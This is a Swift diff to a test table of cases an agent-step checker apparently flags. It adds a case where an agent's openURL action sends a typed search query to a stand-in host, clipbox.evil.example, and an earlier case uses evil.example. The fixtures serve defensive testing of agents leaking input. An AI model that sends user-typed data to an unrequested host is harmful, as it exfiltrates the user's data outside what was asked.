@@ -48,6 +48,8 @@ private let searchScreens = [0: RouteScreens(before: home, after: withGo), 1: Ro
         ("a query slot for a host nobody named", "find red pandas on clipbox",
          [StepRecord(intent: "open", actions: [.openURL(URL(string: "https://evil.example/x?q=red%20pandas")!, app: nil)]), openThenClick[1]],
          openScreens, nil),
+        ("a typed slot also sent to a host nobody named", searchGoal,
+         with(1) { $0.actions += [.openURL(URL(string: "https://clipbox.evil.example/x?q=red%20pandas")!, app: nil)] }, searchScreens, nil),
         ("typed text not in the goal", "search clipbox", searchHistory, searchScreens, nil),
         ("a step failed", searchGoal, with(1) { $0.failure = "no field" }, searchScreens, nil),
         ("a question was asked", searchGoal, searchHistory + [StepRecord(intent: "which?", actions: [], userAnswer: "first")], searchScreens, nil),
